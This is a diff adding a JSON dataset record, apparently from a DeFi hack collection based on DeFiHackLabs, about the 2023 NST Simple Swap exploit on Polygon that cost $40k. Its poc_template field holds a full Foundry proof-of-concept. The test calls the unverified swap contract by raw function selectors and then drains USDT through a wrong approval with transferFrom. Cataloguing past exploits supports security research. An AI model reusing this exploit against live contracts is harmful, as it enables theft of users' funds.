@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230602_nst_simple_swap",
+  "slug": "nstsimpleswap_unverifiedcontr",
+  "vuln_type": "Unverified contract, wrong approval",
+  "protocol_name": "NST Simple Swap",
+  "attack_date": "2023-06-02",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "NST Simple Swap - Unverified contract, wrong approval - Lost: $40k - Lost: $40k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.17;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// REKT - NST Simple Swap\n// Write up Author\n// https://twitter.com/eugenioclrc\n// Reported on https://discord.com/channels/1100129537603407972/1100129538056396870/1114142216923926528\n// @TX\n// https://polygonscan.com/tx/0xa1f2377fc6c24d7cd9ca084cafec29e5d5c8442a10aae4e7e304a4fbf548be6d\n// https://openchain.xyz/trace/polygon/0xa1f2377fc6c24d7cd9ca084cafec29e5d5c8442a10aae4e7e304a4fbf548be6d\n// @Summary\n// Milktech is a software company that explores Polygon web3 technologies and recently ventured into\n// tokens and token payments. They created a token called NST, which maintains a constant price based\n// on USD. Several contracts were developed, with the main one being the swap contract. This contract\n// facilitates a straightforward exchange between two tokens: NST (the internal company token) and USDT,\n// ensuring a consistent price ratio. NST is an ERC-20 token with an additional role called the Minter,\n// allowing specific addresses to mint new tokens. Only the owner of the contract can assign this\n// role. The swap contract is ownable and features two primary functions: buyNST, which takes USDT as input,\n// and sellNST, which takes NST as input. Additionally, the contract includes the ability to pause trading\n// between the tokens. While the token itself was verified, the swap contract was not.\n\n// Exploit Address: https://polygonscan.com/address/0x3bb7a0f2fe88aba35408c64f588345481490fe93\n// Attacker Address: https://polygonscan.com/address/0xcb3585f3e09f0238a3f61838502590a23f15bb5b\n\ncontract NstExploitTest is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    IERC20 usdt = IERC20(0xc2132D05D31c914a87C6611C10748AEb04B58e8F);\n    IERC20 nst = IERC20(0x83eE54ccf462255ea3Ec56Fa8dE6797d679276e7);\n\n    address swapper = 0x9D101E71064971165Cd801E39c6B07234B65aa88;\n\n    function setUp() public {\n        cheats.createSelectFork(\"polygon\", 43_430_814);\n        vm.label(address(usdt), \"USDT\");\n        vm.label(address(nst), \"NST\");\n        vm.label(swapper, \"swapper\");\n\n        assertEq(block.number, 43_430_814);\n    }\n\n    function testExploit() public {\n        usdt.approve(swapper, type(uint256).max);\n        nst.approve(swapper, type(uint256).max);\n\n        // the attacker use balancer to take a flashloan of 40k usd, im gonna mock it\n        // to make it simpler to read\n        deal(address(usdt), address(this), 40_000_000_000); // 40k usd, usdt has 6 decimals\n\n        (bool ret, bytes memory data) = swapper.call(abi.encodeWithSelector(bytes4(0x6e41592c), 40_000_000_000));\n        require(ret, \"call failed\");\n        uint256 retAmount = abi.decode(data, (uint256));\n\n        (ret, data) = swapper.call(abi.encodeWithSelector(bytes4(0x7cd0599b), retAmount));\n        require(ret, \"call2 failed\");\n\n        usdt.transferFrom(swapper, address(this), 31_559_083_207);\n\n        console.log(\"USDT Theft\", usdt.balanceOf(address(this)) - 40_000_000_000);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-06/NST_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$40k"
+  }
+}
